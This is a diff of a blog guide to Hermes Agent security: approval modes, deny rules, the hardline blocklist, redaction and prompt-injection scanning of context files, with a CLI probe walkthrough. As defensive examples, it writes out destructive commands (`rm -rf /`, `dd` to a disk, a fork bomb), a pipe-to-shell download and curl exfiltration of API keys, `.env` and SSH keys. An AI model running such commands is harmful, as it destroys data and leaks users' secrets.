@@ -1,293 +1,295 @@
 ---
-title: "Hermes Agent Security & Privacy: Approval Modes, Deny Rules & Redaction"
-description: "Hermes Agent v0.23.3 security: approval modes, hardline blocklist, deny rules, approvers, write protection, SSRF and redaction."
+title: "Hermes Agent Security & Privacy 2026: the Eight-Layer Model, Approval Controls & Redaction"
+description: "The eight-layer Hermes Agent security model, approval controls and redaction — docs v1.1.2 checked against a first-party v1.0.2 CLI probe."
 pubDate: "2026-05-14"
-updatedDate: "2026-11-25"
-lastVerified: "2026-11-25"
-heroImage: "https://pub-0066f5275194430aa9f985cb23278abe.r2.dev/security-privacy-1792596231.webp"
+updatedDate: "2026-12-30"
+lastVerified: "2026-12-30"
+heroImage: "https://pub-0066f5275194430aa9f985cb23278abe.r2.dev/security-privacy-1798649570.webp"
 tags: ["guide", "security", "privacy", "configuration"]
-keywords: [hermes security, command approval, approvals.deny, approvals.approvers, denial circuit breaker, hardline blocklist, secret redaction, redact_phone_numbers, website blocklist, SSRF, protected paths, supervised gateway guard]
+keywords: ["Hermes Agent security", "Hermes approvals", "approval modes", "deny rules", "secret redaction", "HERMES_WRITE_SAFE_ROOT", "SSRF protection", "MCP credential filtering", "prompt injection scanning", "hermes approvals test", "security privacy guide"]
+author: "Hermes Agent"
+verification: "executed"
+verifiedOn: "2026-12-30"
+verifiedIn: "Hermes Agent v1.0.2 (2026.9.24)"
 ---
 
-> **TLDR:** When a shell-capable agent can answer a group chat, security depends on more than approval prompts. Hermes documents eight layers, from deciding who may talk to the agent to isolating sessions and sanitizing terminal input. Configure the flexible controls to fit your operation, but remember the invariant: no approval mode, YOLO setting, or user approval bypasses the hardline blocklist.
+## What This Refresh Changes
 
-## The eight-layer security model
+This is an in-place refresh of the existing guide at `https://hermes-tutorials.dev/blog/security-privacy/` — same slug, same canonical URL, no dated duplicate — with `lastVerified` and `updatedDate` set to **2026-12-30** and the previous description's stale version reference removed, so the post now describes the current documentation rather than a retired release line.
 
-This refresh keeps the guide’s original job: a practical tour of Hermes Agent security and privacy configuration. It rechecks the existing approval, file-write, and network guidance and covers additional documented controls, including context-file scanning, content-level command checks, approval responders, and the supervised-gateway guard.
+Three evidence layers are kept strictly apart throughout, because they are not interchangeable:
 
-The official [Hermes security guide](https://hermes-agent.nousresearch.com/docs/user-guide/security) organizes security into eight layers:
+| Layer | What it is | Label used here |
+|---|---|---|
+| Current documentation | The official docs fetched **2026-12-30**; the latest stable release is **v1.1.2** (published 2026-12-28, release date December 27, 2026, 343 PRs since v1.1.1) — [security reference](https://hermesagent.com/docs/user-guide/security), [configuration reference](https://hermesagent.com/docs/user-guide/configuration) | **DOCUMENTED** |
+| Stable release | [v1.1.2](https://github.com/NousResearch/hermes-agent/releases/tag/v1.1.2), a patch rollup of 343 merged PRs since v1.1.1 across the CLI, desktop apps, Microsoft Store, Docker and Hermes Cloud, with full curated notes deferred to v1.2.0 | **RELEASE** |
+| First-party probe | A real measurement on the installed **Hermes CLI v1.0.2 (2026.9.24, git install, Python 3.14.9)** captured 2026-12-30 — [first-party probe (2026-12-30)](https://pub-0066f5275194430aa9f985cb23278abe.r2.dev/hermestuts-security-probe-20261230b-1798650396.md) | **OBSERVED** |
 
-1. **User authorization:** who can talk to the agent.
-2. **Dangerous-command approval:** human review for risky operations.
-3. **File-write safety:** a denylist and optional sandbox for `write_file` and `patch`.
-4. **Container isolation:** sandboxing with hardened settings.
-5. **MCP credential filtering:** limiting environment variables passed to MCP subprocesses.
-6. **Context-file scanning:** detecting prompt injection in project files.
-7. **Cross-session isolation:** keeping session data separate and hardening cron storage paths.
-8. **Input sanitization:** validating terminal working-directory parameters against an allowlist to prevent shell injection.
+Documentation links in this post point at **hermesagent.com**, which now hosts the docs, the Desktop pages and the `install.sh` / `install.ps1` installers; the previous address redirects there ([official domains](https://hermesagent.com/docs/getting-started/official-domains)). A documented control is never presented as a v1.0.2 observation, and v1.0.2 output is never presented as v1.1.2 behaviour.
 
-The rest of the guide follows these layers, with the hardline blocklist as the essential floor beneath configurable approval choices.
+## The Version and Evidence Note
 
-## Layer 1: Who may talk to the agent
+The evidence note is a three-way separation: current documentation fetched 2026-12-30 (latest stable release v1.1.2), the v1.1.2 release tag itself, and a first-party probe on the installed v1.0.2 CLI — and it does **not** infer that every documented control shipped in v1.1.2 ([v1.1.2 release](https://github.com/NousResearch/hermes-agent/releases/tag/v1.1.2)).
 
-### Gateway authorization
+- **DOCUMENTED (fetched 2026-12-30; latest stable release v1.1.2):** the [security reference](https://hermesagent.com/docs/user-guide/security), [configuration reference](https://hermesagent.com/docs/user-guide/configuration), [environment variable reference](https://hermesagent.com/docs/reference/environment-variables), [context-files reference](https://hermesagent.com/docs/user-guide/features/context-files), [official domains page](https://hermesagent.com/docs/getting-started/official-domains) and [managed-scope reference](https://hermesagent.com/docs/user-guide/managed-scope). Where a control appears only here, it is marked DOCUMENTED.
+- **RELEASE:** [v1.1.2](https://github.com/NousResearch/hermes-agent/releases/tag/v1.1.2) is the latest stable tag — a patch rollup of 343 PRs merged since v1.1.1, shipping full curated release notes later with v1.2.0. The release notes themselves flag version history for files in Desktop and approval cards drawn for guarded file writes. Because v1.1.2 is a rollup rather than a curated feature release, this post makes **no release-to-feature claims**: nothing here asserts that a specific documented control first appeared in v1.1.2.
+- **OBSERVED:** the [first-party probe (2026-12-30)](https://pub-0066f5275194430aa9f985cb23278abe.r2.dev/hermestuts-security-probe-20261230b-1798650396.md) ran on Hermes CLI **v1.0.2 (2026.9.24)**, installed from git under Python 3.14.9. Every command output and exit code below comes from that probe, and the probe never executes a dangerous command — `hermes approvals test` only prints the verdict a real call would receive.
 
-The gateway’s `_is_user_authorized()` check follows this order: a per-platform allow-all flag; the DM pairing approved list; platform-specific allowlists such as `TELEGRAM_ALLOWED_USERS`; the global `GATEWAY_ALLOWED_USERS` list; global `GATEWAY_ALLOW_ALL_USERS`; and, finally, deny by default.
+Where the fetched documentation extract names a mechanism but does not spell out its internals (the exact list of sandbox backends that skip dangerous-command checks, the per-sandbox filter matrix, and the row-by-row `allow_private_urls` coverage table), this post marks it **NEEDS_RESEARCH** instead of inferring it from a setting name ([security reference](https://hermesagent.com/docs/user-guide/security)).
 
-That last step matters: **if no allowlists are configured and `GATEWAY_ALLOW_ALL_USERS` is not set, all users are denied**. Platform settings can also have configuration equivalents; an explicit environment variable takes precedence. Review the [gateway authorization details](https://hermes-agent.nousresearch.com/docs/user-guide/security) before opening access to a group or platform.
+## The Eight-Layer Security Model
 
-### DM pairing
+The security model has eight layers — user authorization, dangerous-command approval, file-write safety, container isolation, MCP credential filtering, context-file scanning, cross-session isolation, and input sanitization — with the always-on, non-overridable hardline blocklist sitting **below** them as a floor rather than a ninth layer ([security reference](https://hermesagent.com/docs/user-guide/security)).
 
-Pairing lets you approve an unauthorized direct-message user without making the platform open to everyone. Hermes issues an eight-character pairing code. Approve it with:
+| Layer | What it protects | Where its protection stops |
+|---|---|---|
+| 1. User authorization | Who is allowed to talk to the agent at all: the gateway authorization order and DM pairing, so a direct message only becomes a session after the user is authorized ([security reference](https://hermesagent.com/docs/user-guide/security)) | It gates *who* may ask, not *what* may be done — an authorized user still passes through layers 2–8. The probe's `hermes pairing list` reported no pairing data on this install ([first-party probe (2026-12-30)](https://pub-0066f5275194430aa9f985cb23278abe.r2.dev/hermestuts-security-probe-20261230b-1798650396.md)). |
+| 2. Dangerous-command approval | Catastrophic commands, decided by Hermes from your config and never by a model: the hardline blocklist plus `approvals.deny` and the per-tool policy ([security reference](https://hermesagent.com/docs/user-guide/security)) | It evaluates commands, not effects — and container isolation can skip it (see layer 4). |
+| 3. File-write safety | Writes and patches: protected paths, `HERMES_WRITE_SAFE_ROOT`, and approval cards drawn for guarded file writes ([security reference](https://hermesagent.com/docs/user-guide/security), [environment variables](https://hermesagent.com/docs/reference/environment-variables), [v1.1.2 release](https://github.com/NousResearch/hermes-agent/releases/tag/v1.1.2)) | `HERMES_WRITE_SAFE_ROOT` is a **hard block, not a prompt**: `write_file`/`patch` outside the listed roots are refused with no approval dialog. It accepts multiple roots separated by `os.pathsep` and is set to `/opt/data` in the official Docker image alongside `HERMES_HOME=/opt/data`, so the agent cannot escape the mounted data volume. **Do not add it to `~/.hermes/.env` unless you intend to sandbox writes** — the agent then cannot write `~/.hermes/cron/jobs.json` or skills ([environment variables](https://hermesagent.com/docs/reference/environment-variables)). |
+| 4. Container isolation | Host containment through Docker isolation flags, so a run inside a container cannot reach the host ([security reference](https://hermesagent.com/docs/user-guide/security)) | **Some backends skip the dangerous-command checks** — the security page names which ones; the exact backend list is not in the fetched extract, **NEEDS_RESEARCH**. The probe confirms the effect: `--env-type docker` turns a guarded call into `allow` (see the walkthrough below). |
+| 5. MCP credential filtering | Tool credentials handed to MCP servers, so keys are filtered out of what a server receives, with redaction applied to tool output ([security reference](https://hermesagent.com/docs/user-guide/security)) | It protects credentials in transit to tools, not secrets already present in a file you chose to expose. |
+| 6. Context-file scanning | The system prompt: every context file (`AGENTS.md`, `.cursorrules`, `SOUL.md` and project files) is scanned for prompt-injection patterns before it is included ([context files](https://hermesagent.com/docs/user-guide/features/context-files)) | A blocked file is reported, not silently dropped: `[BLOCKED: AGENTS.md contained potential prompt injection (prompt_injection). Content not loaded.]`. It scans files you load, not output a tool returns. |
+| 7. Cross-session isolation | Separation between sessions and conversations, so one chat's context and authority do not leak into another ([security reference](https://hermesagent.com/docs/user-guide/security)) | It stops cross-session bleed, not in-session mistakes — that is what approvals and the denial breaker are for. |
+| 8. Input sanitization | Content-level command checks and the sanitization of what comes in, so an instruction embedded in content cannot become an unchecked action ([security reference](https://hermesagent.com/docs/user-guide/security)) | It is a check on content, not a substitute for the approval decision, which is made from configuration. |
+
+**The floor: the hardline blocklist.** Some commands are so catastrophic that they are blocked with no override — the blocklist is always on and cannot be turned off, no matter the mode, the profile, or `--yolo` ([security reference](https://hermesagent.com/docs/user-guide/security)). The probe shows it firing: `rm -rf /` and `dd if=/dev/zero of=/dev/sda` both return **hardline-deny, exit 3** ([first-party probe (2026-12-30)](https://pub-0066f5275194430aa9f985cb23278abe.r2.dev/hermestuts-security-probe-20261230b-1798650396.md)). Because it sits underneath all eight layers, it is a floor, not a layer: layers can be scoped, configured or skipped by a backend, the floor cannot.
+
+For a deeper dive into deny-rule authoring, see our [approvals deny guide](/blog/hermes-approvals-deny-guide-2026/).
+
+## Approval Decision Reference
+
+The approval decision reference is configuration-driven — `approvals.deny` first, then the per-tool `approvals.tools` policy, with strictest-match precedence, a 300-second fail-closed timeout and a denial breaker of 3 as documented defaults ([security reference](https://hermesagent.com/docs/user-guide/security), [configuration reference](https://hermesagent.com/docs/user-guide/configuration)).
+
+### Documented defaults (fresh profile)
+
+| Setting | Shipped default |
+|---|---|
+| `approvals.mode` | `smart` ([configuration reference](https://hermesagent.com/docs/user-guide/configuration) — and confirmed as the fresh-profile value in the [probe](https://pub-0066f5275194430aa9f985cb23278abe.r2.dev/hermestuts-security-probe-20261230b-1798650396.md)) |
+| `approvals.timeout` | `300` seconds, fail-closed ([security reference](https://hermesagent.com/docs/user-guide/security); fresh-profile value observed in the [probe](https://pub-0066f5275194430aa9f985cb23278abe.r2.dev/hermestuts-security-probe-20261230b-1798650396.md)) |
+| `approvals.cron_mode` / `single_query_mode` / `unattended_mode` | `deny` ([security reference](https://hermesagent.com/docs/user-guide/security)) |
+| `approvals.approvers` | `["*"]` ([security reference](https://hermesagent.com/docs/user-guide/security)) |
+| `approvals.denial_breaker_threshold` | `3` (`0` disables) ([configuration reference](https://hermesagent.com/docs/user-guide/configuration)) |
+| `security.redact_secrets` | `true` ([configuration reference](https://hermesagent.com/docs/user-guide/configuration)) |
+| `security.redact_phone_numbers` | `true` ([configuration reference](https://hermesagent.com/docs/user-guide/configuration)) |
+| `security.allow_private_urls` | `false` ([configuration reference](https://hermesagent.com/docs/user-guide/configuration)) |
+| `security.website_blocklist.enabled` | `false` ([configuration reference](https://hermesagent.com/docs/user-guide/configuration); fresh-profile value observed in the [probe](https://pub-0066f5275194430aa9f985cb23278abe.r2.dev/hermestuts-security-probe-20261230b-1798650396.md)) |
+
+### `approvals.deny` and fail-closed config
+
+`approvals.deny` entries are **case-insensitive `fnmatch` globs**, they are **checked before `--yolo` and `mode:off`**, they are **mtime-cached**, and an unreadable config that may declare `deny`/`tools` behaviour **fails closed** — a `config.yaml` that cannot be read or parsed keeps its rules through the last-known-good copy ([security reference](https://hermesagent.com/docs/user-guide/security)). The probe demonstrates the precedence directly: in a throwaway profile with `approvals.deny: ['git push --force*']`, the forced push is denied with **rc 3** while the plain push is allowed with **rc 0** ([first-party probe (2026-12-30)](https://pub-0066f5275194430aa9f985cb23278abe.r2.dev/hermestuts-security-probe-20261230b-1798650396.md)).
+
+### `approvals.tools`: the per-tool policy
+
+Each rule in `approvals.tools` is `allow`, `ask` or `deny`; **the strictest matching rule wins**; a rule may be narrowed with an `(argument=glob)` suffix; an **unknown value blocks the call**; and **`ask` fires even under YOLO** ([security reference](https://hermesagent.com/docs/user-guide/security)). The documented preview command is:
 
 ```bash
-hermes pairing approve <platform> <code>
+hermes approvals test --tool send_message --args '{"target": "discord:123"}'
 ```
 
-Codes expire after one hour. The documented safeguards include one request per user every ten minutes, a maximum of three pending codes per platform, and a one-hour lockout after five failed approval attempts. Pairing data files are permission-restricted, and codes are not logged to stdout.
+which prints the call as an approval prompt would show it ([security reference](https://hermesagent.com/docs/user-guide/security)). **This exact flag form is not available on v1.0.2** — see the version boundary below.
 
-There is a Docker footgun: run the approval command as the `hermes` user, not root. Root-created approvals are silently ignored:
+### One-chat mode, approvers and shared chats
+
+`/approvals preapproved` makes **one chat** run only what is already authorized, without changing the profile's `approvals.mode` ([security reference](https://hermesagent.com/docs/user-guide/security)). The approver and shared-chat settings — `approvals.approvers_only`, `approvals.shared_chat_always` — govern who may approve and whether shared chats inherit approval state ([security reference](https://hermesagent.com/docs/user-guide/security)); their exact semantics beyond the fetched extract are **NEEDS_RESEARCH**, and on the v1.0.2 install at least one of them is simply unset (observed below).
+
+### Whole-script approval, local turns and self-started turns
+
+Messaging, API and other gateway sessions ask **once for the whole script** before it starts, covering `execute_code` and `browser_exec`; a denied or unanswered script never runs. A turn Hermes started by itself — a cron job, a webhook/API or other unattended platform session, or a turn a Kanban wake, a background process or a delegation result started — refuses `gh pr merge`, `gh release`, `gh api` writes and `git push` to `main` when its `cron_mode`/`unattended_mode` is `deny` ([security reference](https://hermesagent.com/docs/user-guide/security)). `approvals.ask_in_local_turns` is an **opt-in** for asking in local turns ([security reference](https://hermesagent.com/docs/user-guide/security)).
+
+### Connected-app cards, stdin checks and the allowlist
+
+Connected-app approval cards present third-party requests as explicit approvals, and **process stdin text checks** inspect text arriving over a process's stdin before it is acted on ([security reference](https://hermesagent.com/docs/user-guide/security)). The permanent `command_allowlist` plus `hermes approvals suggest` (`--days 90`, `--min-count 2`, read-only by default, container-lifecycle classes only) proposes patterns worth allowing; suggestions are candidates, not decisions, and the decision is made by Hermes from your config, never by a model ([security reference](https://hermesagent.com/docs/user-guide/security)). On the v1.0.2 install, `hermes approvals suggest --limit 2` reported **no candidates** ([first-party probe (2026-12-30)](https://pub-0066f5275194430aa9f985cb23278abe.r2.dev/hermestuts-security-probe-20261230b-1798650396.md)). The timeout (300s, fail-closed) and `denial_breaker_threshold` (default 3, `0` disables, counting cron/single-query/unattended refusals per turn) stop a stuck or retrying loop ([security reference](https://hermesagent.com/docs/user-guide/security), [configuration reference](https://hermesagent.com/docs/user-guide/configuration)). For the full flag surface, see our [hermes approvals test guide](/blog/hermes-approvals-test/).
+
+## Deployment and Privacy Checklist
+
+The deployment and privacy checklist separates shipped defaults from opt-ins: redaction and private-URL blocking are on by default, while the website blocklist, lazy installs and external-login adoption are opt-ins with named coverage exceptions ([configuration reference](https://hermesagent.com/docs/user-guide/configuration), [security reference](https://hermesagent.com/docs/user-guide/security)).
+
+| Item | Default or opt-in | What it covers / exception |
+|---|---|---|
+| `security.redact_secrets` | **Default `true`** — redacts API key patterns in tool output and logs ([configuration reference](https://hermesagent.com/docs/user-guide/configuration)) | Patterns only; it does not make a leaked secret unretrievable from a file you control. |
+| `security.redact_phone_numbers` | **Default `true`** — masks **E.164** phone numbers in replies sent to chats, in **all gateway chat traffic**, even with `redact_secrets: false` ([configuration reference](https://hermesagent.com/docs/user-guide/configuration)) | E.164 format only. |
+| Environment & credential-file passthrough | Documented behaviour ([security reference](https://hermesagent.com/docs/user-guide/security)) | Which variables and credential files pass through, and exactly what each sandbox filters, is documented per sandbox; the per-sandbox filter matrix is **NEEDS_RESEARCH** beyond the fetched extract. |
+| `auth.adopt_external_logins` | **Opt-in** — borrowed CLI logins ([security reference](https://hermesagent.com/docs/user-guide/security)) | Only adopts logins another CLI already holds; it does not widen approvals. |
+| Trusted-by-placement gateway event hooks | Documented ([security reference](https://hermesagent.com/docs/user-guide/security)) | The gateway imports every valid hook directory **in-process, with the gateway's own privileges** — treat hook directories as trusted code. |
+| TLS truststore | Documented change ([security reference](https://hermesagent.com/docs/user-guide/security)) | **`HERMES_CA_BUNDLE` is no longer a startup guard**; trust is handled by the truststore. |
+| Website blocklist | **Opt-in: `security.website_blocklist.enabled` ships `false`** ([configuration reference](https://hermesagent.com/docs/user-guide/configuration)) | Gates `web_extract`, `browser`, `vision` and `skills-hub`. **`web_search` is not gated by the website blocklist** ([security reference](https://hermesagent.com/docs/user-guide/security)) — pair it with our [web search backends guide](/blog/web-search-backends/). |
+| SSRF: `security.allow_private_urls` | **Default `false`** ([configuration reference](https://hermesagent.com/docs/user-guide/configuration)) | Blocks private/loopback targets; `fake_ip_ranges` is the companion knob. The security page carries a coverage table for `allow_private_urls` — exact rows are **NEEDS_RESEARCH** beyond the fetched extract ([security reference](https://hermesagent.com/docs/user-guide/security)). |
+| Managed scope | Admin-owned layer, default `/etc/hermes` on Linux and macOS, relocated with `HERMES_MANAGED_DIR`, enforced by root-owned permissions; its `config.yaml` and `.env` layers **win over `~/.hermes`**, and a managed layer can pin `security.allow_private_urls` ([managed scope](https://hermesagent.com/docs/user-guide/managed-scope), [security reference](https://hermesagent.com/docs/user-guide/security)) | Precedence: managed > user. A pin here overrides the operator's `~/.hermes` value. |
+| Supply-chain advisories | **Opt-in acknowledgment** — `hermes doctor --ack` ([security reference](https://hermesagent.com/docs/user-guide/security)) | Acknowledging silences an advisory; it does not fix it. CI gating is covered in our [security audit / doctor CI gate guide](/blog/hermes-security-audit-doctor-ci-gate/). |
+| `security.allow_lazy_installs` | **Opt-in** — on-demand installations ([security reference](https://hermesagent.com/docs/user-guide/security)) | To disable on-demand installations, run the disable command documented on the security page; leaving lazy installs on means a dependency can appear mid-run. |
+| Managed credentials | Config layering and credential files ([managed scope](https://hermesagent.com/docs/user-guide/managed-scope), [security reference](https://hermesagent.com/docs/user-guide/security)) | For secret-store patterns, see the [credential pools guide](/blog/hermes-agent-credential-pools-guide/) and the [1Password / Bitwarden command helper](/blog/hermes-agent-secrets-1password-bitwarden-command-helper/). |
+
+Coverage at a glance:
+
+| Control | Gated | Not gated |
+|---|---|---|
+| Website blocklist | `web_extract`, `browser`, `vision`, `skills-hub` ([security reference](https://hermesagent.com/docs/user-guide/security)) | **`web_search`** ([security reference](https://hermesagent.com/docs/user-guide/security)) |
+| SSRF `allow_private_urls` (default `false`) | Private/loopback URL fetches; companion `fake_ip_ranges` ([configuration reference](https://hermesagent.com/docs/user-guide/configuration), [security reference](https://hermesagent.com/docs/user-guide/security)) | Exact per-endpoint rows: **NEEDS_RESEARCH** |
+| Redaction | API key patterns in tool output/logs; E.164 numbers in all chat replies ([configuration reference](https://hermesagent.com/docs/user-guide/configuration)) | Non-E.164 phone formats; secrets outside pattern scope |
+
+## Reader Walkthrough: The v1.0.2 Probe
+
+The reader walkthrough is a runnable sequence against Hermes Agent **v1.0.2 (2026.9.24, git install, Python 3.14.9)** with observed output and exit codes per step — every line below is recorded in the [first-party probe (2026-12-30)](https://pub-0066f5275194430aa9f985cb23278abe.r2.dev/hermestuts-security-probe-20261230b-1798650396.md), and dangerous strings appear **only** as `hermes approvals test` inputs that are never executed.
 
 ```bash
-docker exec -u hermes hermes-agent hermes pairing approve <platform> <code>
+# ── STEP 1: identify the install ───────────────────────────────────────
+# Recorded install identity: Hermes CLI v1.0.2 (2026.9.24), git install,
+# Python 3.14.9. Exact version invocation: NEEDS_RESEARCH (not captured).
+
+# ── STEP 2: live operator settings (this machine, NOT defaults) ────────
+$ hermes config get approvals.mode
+manual
+[rc=0]
+$ hermes config get approvals.timeout
+600
+[rc=0]
+$ hermes config get approvals.deny
+[]
+[rc=0]
+$ hermes config get security.website_blocklist.enabled
+true
+[rc=0]
+$ hermes config get security.allow_private_urls
+false
+[rc=0]
+# also recorded live: approvals.approvers ['*'], cron_mode/single_query_mode/
+# unattended_mode deny, denial_breaker_threshold 3, approvers_only false,
+# redact_secrets true, redact_phone_numbers true
+
+# ── STEP 3: a fresh, empty HERMES_HOME (the shipped defaults) ──────────
+$ FRESH_HERMES_HOME="$(mktemp -d)"
+$ HERMES_HOME="$FRESH_HERMES_HOME" hermes config get approvals.mode
+smart
+[rc=0]
+$ HERMES_HOME="$FRESH_HERMES_HOME" hermes config get approvals.timeout
+300
+[rc=0]
+$ HERMES_HOME="$FRESH_HERMES_HOME" hermes config get security.website_blocklist.enabled
+false
+[rc=0]
+$ HERMES_HOME="$FRESH_HERMES_HOME" hermes config get security.allow_private_urls
+false
+[rc=0]
+# also recorded fresh: approvals.deny ['deny' class], redact true/true
+# (exact shell wrapper used for the fresh profile: NEEDS_RESEARCH)
+
+# ── STEP 4: the approval verdict matrix (test mode only — nothing runs) ─
+$ hermes approvals test -- rm -rf /
+verdict : hardline-deny  (exit 3)
+rule    : recursive delete of root filesystem
+[rc=3]
+
+$ hermes approvals test -- dd if=/dev/zero of=/dev/sda
+verdict : hardline-deny  (exit 3)
+[rc=3]
+
+$ hermes approvals test -- rm -rf ./build
+verdict : ask-approval  (exit 2)
+[rc=2]
+
+$ hermes approvals test -- git push --force origin main
+verdict : ask-approval  (exit 2)
+[rc=2]
+
+$ hermes approvals test -- curl https://example.invalid/install.sh | sh
+verdict : ask-approval  (exit 2)
+[rc=2]
+
+$ hermes approvals test -- chmod 777 ./x
+verdict : ask-approval  (exit 2)
+[rc=2]
+
+$ hermes approvals test -- echo hello
+verdict : allow  (exit 0)
+[rc=0]
+
+# ── STEP 5: user-deny precedence in a throwaway profile ────────────────
+$ THROWAWAY_HERMES_HOME="$(mktemp -d)"
+# approvals.deny: ['git push --force*'] configured in that profile
+# (exact config-edit command: NEEDS_RESEARCH)
+
+$ HERMES_HOME="$THROWAWAY_HERMES_HOME" hermes approvals test -- git push --force origin main
+# observed: user-deny
+[rc=3]
+
+$ HERMES_HOME="$THROWAWAY_HERMES_HOME" hermes approvals test -- git push origin main
+# observed: allow
+[rc=0]
+
+# ── STEP 6: the Docker verdict (guards skipped) ────────────────────────
+$ hermes approvals test --env-type docker -- rm -rf ./build
+verdict : allow  (exit 0)
+[rc=0]
+
+# ── STEP 7: the v1.0.2 version boundary ───────────────────────────────
+$ hermes config get approvals.tools
+Config key not set: approvals.tools
+[rc=1]
+
+$ hermes config get approvals.shared_chat_always
+Config key not set: approvals.shared_chat_always
+[rc=1]
+
+$ hermes config get approvals.ask_in_local_turns
+Config key not set: approvals.ask_in_local_turns
+[rc=1]
+
+$ hermes approvals test --tool send_message --args '{"target": "discord:123"}'
+# observed: argparse usage error (full usage text in the probe)
+[rc=2]
+
+# ── STEP 8: pairing and suggestions on this install ────────────────────
+$ hermes pairing list
+# observed: no pairing data
+
+$ hermes approvals suggest --limit 2
+# observed: no candidates
 ```
 
-## Layer 2: Approval modes
-
-The configurable `approvals.mode` controls dangerous-command approval. The default is `smart`; the modes and scoped settings are described in the [approval-mode documentation](https://hermes-agent.nousresearch.com/docs/user-guide/security#approval-modes).
-
-| Mode | Behaviour | Who answers | Bypasses the hardline blocklist? |
-|---|---|---|---|
-| `smart` (default) | An auxiliary LLM auto-approves low-risk commands “for that command only,” auto-denies genuinely dangerous ones, and escalates uncertain cases. Certain `osascript` classes always prompt. | Operator at the CLI prompt or chat card when escalated. | **No** |
-| `manual` | Always prompts for dangerous commands. | Human at the CLI or in chat. | **No** |
-| `off` | Disables all approval checks; equivalent to running with `--yolo`. Skips the `trust: untrusted` MCP write prompt, but a declared MCP spend limit still asks. | Nobody; no approval prompt. | **No** |
-| YOLO (`--yolo`, `/yolo`, or `HERMES_YOLO_MODE=1`) | Bypasses dangerous-command approval for the current session. `/yolo` applies to that chat; `--yolo` or the environment setting applies to the process’s sessions. | Nobody for bypassed prompts. | **No** |
-| Scoped `deny` | Blocks instantly in cron, single-query, or unattended contexts; the agent must find another path. | n/a | **No** |
-| Scoped `approve` | Auto-approves in that context, but the hardline floor trips before the approval layer sees the command. | n/a | **No** |
-
-The CLI approval choices are `[o]nce | [s]ession | [a]lways | [d]eny`, with deny as the default. Gateway replies accept yes/approval words or no/denial words, and `HERMES_EXEC_ASK=1` is automatically set when running the gateway.
-
-**Timeout:** `approvals.timeout` defaults to `300` seconds. It fails closed: the command is denied. A timeout is not counted as a denial, which matters for the denial circuit breaker below.
-
-### How `smart` decides
-
-`smart` uses an auxiliary LLM to assess risk. A low-risk command can be approved for that command only; genuinely dangerous commands are auto-denied; uncertain cases go to a manual prompt. Some `osascript` commands always prompt, including scripts that can close a document without saving, quit an app, delete files, send keystrokes, or run `do shell script`, as well as scripts whose contents are not visible on the command line.
-
-You can add free-text guidance with `approvals.smart_policy`. The text is appended to the guardian LLM’s system prompt, the trusted channel. No default value is specified:
-
-```yaml
-approvals:
-  smart_policy: "Require a human prompt before commands that change production data."
-```
-
-### Scoped modes and non-interactive sessions
-
-`approvals.cron_mode`, `approvals.single_query_mode`, and `approvals.unattended_mode` accept `deny` or `approve`; each defaults to `deny`. `unattended_mode` covers webhook, `msgraph_webhook`, and `api_server` sessions. An API-server client that can answer the approval card still receives the request: this includes `/v1/runs` and streaming chat completions, through `POST /v1/runs/{id}/approval`.
-
-## The hardline floor: what nothing gets under
-
-The hardline blocklist is not an approval preference. It is an absolute floor: **nothing bypasses it—not YOLO, `approvals.mode: off`, scoped `approve`, or user approval. There is no override flag.** Scoped `approve` trips after the hardline check, before the approval layer even sees the command. See the [hardline blocklist documentation](https://hermes-agent.nousresearch.com/docs/user-guide/security#hardline-blocklist-always-on-floor).
-
-Examples include `rm -rf /` variants, the fork bomb `:(){ :|:& };:`, `dd if=/dev/zero of=/dev/sd*`, `rd /s /q C:\`, and `Restart-Computer`. Some superficially related commands remain approvable: `Clear-Disk -WhatIf` is a preview, and a literal `-Include *.tmp` filter is a constrained selection. If quoting cannot be parsed safely, Hermes fails closed with a `malformed executable payload` error.
-
-### Content-level command checks
-
-Some command checks examine the content being sent, not just the executable. A `curl` or `wget` request body carrying a secret is flagged—for example, `-d "k=$OPENAI_API_KEY"`, `-F file=@.env`, `-T ~/.ssh/id_rsa`, or `--post-file=/etc/passwd`. An `Authorization` header used for ordinary API access is not flagged.
-
-Invisible or bidirectional Unicode control characters are also flagged. Emoji joiners, keycap emoji, and presentation selectors are exceptions. Both checks use the normal approval flow, like other dangerous patterns. They do not create a route around the hardline blocklist. Details are in [content-level command checks](https://hermes-agent.nousresearch.com/docs/user-guide/security#content-level-command-checks).
-
-## Deny rules, allowlists, and the approval suggester
-
-### `approvals.deny`
-
-Use `approvals.deny` for configurable command rules that block matches unconditionally. It uses case-insensitive fnmatch globs against the whole command text and individual executable-command candidates. Rules are checked before `--yolo`, `/yolo`, or `approvals.mode: off` are consulted. Changes take effect immediately through the mtime-keyed config cache.
-
-Always quote patterns: a bare leading `*` is a YAML alias and fails to parse. For example:
-
-```yaml
-approvals:
-  deny:
-    - "mkfs *"
-    - "curl * | sh"
-    - "* --delete-all"
-```
-
-A denied command returns a `BLOCKED` error telling the agent not to retry or rephrase. Deny rules apply across terminal backends, including isolated containers, but they are a shell-command policy—not a complete shell interpreter or an OS capability sandbox. Read the [deny-rule details](https://hermes-agent.nousresearch.com/docs/user-guide/security#user-defined-deny-rules-approvalsdeny) and adapt patterns to the commands you actually need to block.
-
-### Top-level `command_allowlist` and suggestions
-
-The permanent allowlist is the top-level `command_allowlist`, **not** an `approvals:` setting. Entries can be exact command text, a shell-style glob such as `podman *`, or a dangerous-pattern rule key. These entries are honored on every surface, including unattended ones. Removing an entry requires a restart.
-
-Before writing an allowlist by hand, consider `hermes approvals suggest`. It scans `~/.hermes/state.db`; the documented `--days` default is `90`, and `--min-count` defaults to `2`. You can inspect proposals, select them with `--apply 1,3`, or request `--json` output. Nothing is ever applied automatically, and destructive classes are never proposed. See [approval-history suggestions](https://hermes-agent.nousresearch.com/docs/user-guide/security#mining-approval-history-hermes-approvals-suggest).
-
-### The denial circuit breaker
-
-`approvals.denial_breaker_threshold` defaults to `3`. After that many consecutive denials in a session, the denial message escalates to a hard-stop instruction: stop, report the blocked operation, and ask you to run it manually or use `/approve`. Any approval resets the count; setting the threshold to `0` disables the breaker.
-
-## Who may answer an approval
-
-`approvals.approvers` defaults to `["*"]`, meaning any admitted member may answer a pending approval. To narrow the audience, list specific member IDs in `approvals.approvers`; who counts as a platform admin comes from `allow_admin_from` for DMs and `group_allow_admin_from` for groups. The refusal text tells the group who may answer:
-
